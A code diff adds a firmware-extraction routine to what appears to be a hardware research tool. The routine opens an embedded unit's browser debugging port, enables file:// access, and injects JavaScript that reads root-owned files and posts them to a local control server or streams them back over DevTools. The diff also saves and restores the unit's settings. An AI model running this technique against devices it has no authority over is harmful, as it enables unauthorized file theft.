@@ -18,11 +18,12 @@ Nothing here writes to the unit except the browser's switches, which are put
 back, and the three app settings, which are put back with them.
 """
 import json
+import os
 import re
 import time
 import urllib.request
 
-from . import cli, control, dapi, identify, log
+from . import cli, control, dapi, identify, log, state
 
 PORT = 9222
 
@@ -198,11 +199,13 @@ def switch_file_from_script(text):
             return path
     return None
 
-def _only_debug_port(host, passwords):
+def _only_debug_port(host, passwords, extra=""):
     session, _pw = cli.login(host, passwords)
     try:
-        session.run("devtools set-cmdline-switch %s"
-                    % cli.quote_arg(control.plain_switches(PORT)),
+        want = control.plain_switches(PORT)
+        if extra:
+            want = "%s %s" % (want, extra)
+        session.run("devtools set-cmdline-switch %s" % cli.quote_arg(want),
                     total=30, require=False)
         return True
     finally:
@@ -210,6 +213,210 @@ def _only_debug_port(host, passwords):
             session.close()
         except Exception:
             pass
+
+
+# What the page runs to read a file off the unit. The read is one
+# XMLHttpRequest - `fetch` will not take a file:// URL - and the bytes are
+# kept on the page so they can be handed over either way.
+READ_JS = """new Promise(function(res){
+ var x=new XMLHttpRequest();
+ x.open('GET','file://%(path)s');
+ x.responseType='arraybuffer';
+ x.onload=function(){
+  var n=x.response?x.response.byteLength:0;
+  if(!n){res('read nothing');return}
+  window.__b=new Uint8Array(x.response);
+  window.__c=function(i,m){var s='',b=window.__b.subarray(i,i+m);
+   for(var k=0;k<b.length;k+=8192){s+=String.fromCharCode.apply(null,b.subarray(k,k+8192))}
+   return btoa(s)};
+  var u='http://%(server)s:%(port)d/upload/%(name)s';
+  var done=function(w){res('read '+n+' '+w)};
+  try{
+   fetch(u,{method:'POST',mode:'no-cors',body:x.response})
+    .then(function(){done('and posted it')})
+    .catch(function(e){done('and the post failed: '+e)});
+  }catch(e){done('and the post could not start: '+e)}
+ };
+ x.onerror=function(){res('could not read it')};
+ x.onabort=function(){res('the read was refused')};
+ x.send();
+})"""
+
+# How much of the file to carry back in one protocol message when the post
+# does not arrive. 48 KiB of bytes is 64 KiB of base64, which every websocket
+# on these units has carried already.
+CHUNK = 49152
+
+
+def _chunks(cdp, size):
+    """Read the bytes the page is holding, over the protocol, in pieces."""
+    import base64
+    out = b""
+    while len(out) < size:
+        r = cdp.send("Runtime.evaluate",
+                     expression="window.__c(%d,%d)" % (len(out), CHUNK),
+                     returnByValue=True)
+        val = (((r or {}).get("result") or {}).get("result") or {}).get("value")
+        if not val:
+            log.warn("the page stopped handing bytes back at %d of %d"
+                     % (len(out), size))
+            break
+        try:
+            out += base64.b64decode(val)
+        except Exception as e:
+            log.warn("could not decode what came back: %s" % e)
+            break
+    return out
+
+
+def mangled(path):
+    """Did a Windows shell rewrite this Unix path before we saw it?
+
+    Git Bash turns an argument that looks like an absolute Unix path into a
+    Windows one, so `/usr/bin/wal-e` arrives as `C:/Program Files/Git/usr/...`
+    and the unit is asked for a file it has never heard of. The browser's error
+    for that is four words long, so it is worth saying here instead.
+    """
+    return not path.startswith("/") or ":" in path
+
+
+# The two binaries that answer everything about a firmware nobody has: the
+# browser that reads the switch file, and the program every download in the
+# payload goes through.
+WORTH_PULLING = ("/usr/bin/wal-e", "/bin/busybox")
+
+
+def pull_one(cdp, ctl, path, outdir):
+    """Copy one file off the unit, on a page and a server already open.
+
+    Returns the local path, or None. The page posts it to the control server
+    when the browser allows that, and hands it back over the debugging port
+    when it does not.
+    """
+    import base64   # noqa: F401  (used by _chunks)
+    import os
+    import time
+
+    name = os.path.basename(path.rstrip("/")) or "root"
+    # The page has to be on a file:// origin of its own before it may read
+    # another file, and a directory renders.
+    cdp.send("Page.enable")
+    cdp.send("Page.navigate", url="file://%s/" % os.path.dirname(path))
+    time.sleep(1.5)
+    before = len(ctl.uploads)
+    r = cdp.send("Runtime.evaluate",
+                 expression=READ_JS % {"path": path, "name": name,
+                                       "server": ctl.advertise,
+                                       "port": ctl.port},
+                 awaitPromise=True, returnByValue=True)
+    said = (((r or {}).get("result") or {}).get("result") or {}).get("value")
+    log.info("%s: %s" % (path, said or "no answer"))
+    size = 0
+    for word in (said or "").split():
+        if word.isdigit():
+            size = int(word)
+            break
+    if not size:
+        log.warn("%s could not be read on the unit" % path)
+        return None
+    if "posted it" in (said or ""):
+        for _ in range(30):
+            if len(ctl.uploads) > before:
+                break
+            time.sleep(1)
+    local = ctl.uploads.get(name)
+    if local and os.path.exists(local) and os.path.getsize(local) == size:
+        # The server writes an upload into its own directory, which for a
+        # `probe` run is a temporary one it deletes on the way out - so the
+        # one thing that run exists to bring back would go with it.
+        want = os.path.join(outdir, name)
+        if os.path.abspath(local) != os.path.abspath(want):
+            try:
+                import shutil
+                shutil.move(local, want)
+                local = want
+            except OSError as e:
+                log.warn("could not move %s to %s: %s" % (local, want, e))
+        log.ok("%s is here as %s (%d bytes)" % (path, local, size))
+        return local
+    log.info("the post did not arrive, so it comes back over the debugging "
+             "port instead, %d KiB at a time" % (CHUNK // 1024))
+    body = _chunks(cdp, size)
+    local = os.path.join(outdir, name)
+    with open(local, "wb") as f:
+        f.write(body)
+    if len(body) == size:
+        log.ok("%s is here as %s (%d bytes)" % (path, local, len(body)))
+        return local
+    log.warn("%s came back short: %d of %d bytes, kept as %s"
+             % (path, len(body), size, local))
+    return None
+
+
+def pull(host, passwords, paths, outdir, port=8399):
+    """Copy files off a unit through its browser. Returns {path: local file}.
+
+    Needs no root and runs nothing on the unit: the browser already runs as
+    root, and `--allow-file-access-from-files` is what lets a page on it read
+    the rest of the filesystem. The switches are put back afterwards.
+    """
+    import os
+    import time
+
+    got = {}
+    try:
+        os.makedirs(outdir, exist_ok=True)
+    except OSError as e:
+        log.fail("cannot write to %s: %s" % (outdir, e))
+        return got
+    for path in paths:
+        if mangled(path):
+            log.fail("%s is not a path on the unit. A Windows shell rewrites "
+                     "one that starts with a slash; run this with "
+                     "MSYS_NO_PATHCONV=1, or from PowerShell or cmd" % path)
+            return got
+    log.step("copying files off this unit through its own browser")
+    log.info("this needs no root and executes nothing on the unit; it sets "
+             "the browser's switches and puts them back")
+    if not _only_debug_port(host, passwords, control.FILE_ACCESS):
+        log.fail("could not set the browser's switches")
+        return got
+    was = _draw(host)
+    try:
+        with control.Control(host, port=port, servedir=outdir,
+                             uploaddir=outdir) as ctl:
+            pages = []
+            for n in range(60):
+                time.sleep(5)
+                try:
+                    pages = [t for t in targets(host)
+                             if t.get("webSocketDebuggerUrl")]
+                except Exception as e:
+                    log.debug("tcp/%d: %s" % (PORT, e))
+                if pages:
+                    break
+                if n % 6 == 5:
+                    control.spawn_renderer(host, cdp_port=PORT)
+            if not pages:
+                log.fail("the browser never gave us a page to read with")
+                return got
+            # A long timeout on purpose: the page reads the file and posts it
+            # before it answers, and a megabyte off a slow unit takes longer
+            # than a page load.
+            cdp = Cdp(pages[0]["webSocketDebuggerUrl"], timeout=90.0)
+            try:
+                for path in paths:
+                    local = pull_one(cdp, ctl, path, outdir)
+                    if local:
+                        got[path] = local
+            finally:
+                try:
+                    cdp.close()
+                except Exception:
+                    pass
+    finally:
+        _put_back(host, passwords, was)
+    return got
 
 
 # The hub refuses a URL that is not well formed, and `about:blank` is not. Its
@@ -222,8 +429,20 @@ def _only_debug_port(host, passwords):
 DRAW_URLS = ("about:blank", "http://127.0.0.1/", "http://127.0.0.1:8080/")
 
 
+def ours(value):
+    """Is this app URL one this tool left behind rather than the unit's own?"""
+    text = str(value or "")
+    if not text:
+        return False
+    return text in DRAW_URLS or "/oob" in text or "about:blank" in text
+
+
 def _draw(host, urls=DRAW_URLS):
-    was = {}
+    st = state.State(os.path.join(state.data_root(), "hubs"), host)
+    # What this unit had before any run of ours. Kept in its state file,
+    # because a run that dies between setting and restoring would otherwise
+    # leave the next run recording our own URL as the unit's.
+    was = dict(st.get("peek_was") or {})
     try:
         chan = dapi.Session(host, timeout=25.0)
     except Exception as e:
@@ -232,10 +451,18 @@ def _draw(host, urls=DRAW_URLS):
     try:
         for name in ("Device.SetupCompleted", "Dvms.HubApp.Url",
                      "Dvms.HubApp.OobUrl"):
+            if name in was:
+                continue
             try:
-                was[name] = chan.value(name)
+                now = chan.value(name)
             except Exception:
-                pass
+                continue
+            if name != "Device.SetupCompleted" and ours(now):
+                log.debug("%s is already %r, which an earlier run of ours left; "
+                          "not recording it as this unit's own" % (name, now))
+                continue
+            was[name] = now
+        st.set(peek_was=was)
         try:
             chan.set_value("Device.SetupCompleted", True)
         except Exception as e:
@@ -260,22 +487,54 @@ def _draw(host, urls=DRAW_URLS):
     return was
 
 
+# How long to keep trying to clear the switches. epsh holds a session for
+# about three minutes after the one this command used to set them, so a read
+# that finishes quickly has to wait the hold out rather than give up.
+CLEAR_TRIES = 5
+CLEAR_GAP = 45
+
+
 def _put_back(host, passwords, was):
-    # Clear them outright rather than leave the debugging port open: this runs
-    # on somebody else's unit and should leave nothing of ours behind.
-    try:
-        session, _pw = cli.login(host, passwords)
+    """Undo everything this command changed, and say what would not undo."""
+    import time
+
+    log.step("putting this unit back")
+    cleared = False
+    for n in range(CLEAR_TRIES):
         try:
-            session.run("devtools set-cmdline-switch %s" % cli.quote_arg(""),
-                        total=20, require=False)
-            log.info("the browser's switches are cleared")
-        finally:
+            session, _pw = cli.login(host, passwords)
             try:
-                session.close()
-            except Exception:
-                pass
-    except Exception as e:
-        log.debug("could not clear the switches: %s" % e)
+                session.run("devtools set-cmdline-switch %s"
+                            % cli.quote_arg(control.CLEAR),
+                            total=20, require=False)
+                cleared = True
+                back = (session.run("devtools show-cmdline-switch",
+                                    total=20, require=False) or "").strip()
+                left = back.split(":", 1)[-1].strip()
+                if left:
+                    log.info("the browser's switches are cleared; its CLI now "
+                             "shows %r" % left[:60])
+                else:
+                    log.info("the browser's switches are cleared")
+            finally:
+                try:
+                    session.close()
+                except Exception:
+                    pass
+        except Exception as e:
+            log.debug("clearing the switches (%d of %d): %s"
+                      % (n + 1, CLEAR_TRIES, str(e)[:120]))
+        if cleared:
+            break
+        if n + 1 < CLEAR_TRIES:
+            log.info("the hub is still holding the session this command used; "
+                     "waiting %ds for it to expire" % CLEAR_GAP)
+            time.sleep(CLEAR_GAP)
+    if not cleared:
+        log.warn("could not clear the browser's switches: this unit is left "
+                 "with its debugging port open and a page able to read its "
+                 "own files. Any later run of any command clears it, and so "
+                 "does `devtools clr-cmdline-switch` on its CLI")
     if not was:
         return
     try:
@@ -283,10 +542,14 @@ def _put_back(host, passwords, was):
         try:
             for name, value in was.items():
                 chan.set_value(name, "" if value is None else value)
+            log.info("the app settings are back to what they were")
+            state.State(os.path.join(state.data_root(), "hubs"), host).set(peek_was={})
         finally:
             chan.close()
     except Exception as e:
-        log.debug("could not put the app settings back: %s" % e)
+        log.warn("could not put the app settings back (%s); this unit is left "
+                 "pointed at a page of ours, which `unlock` or `probe` will "
+                 "put right" % str(e)[:120])
 
 
 def run(host, passwords, paths=None, cmdline=True, find=True):
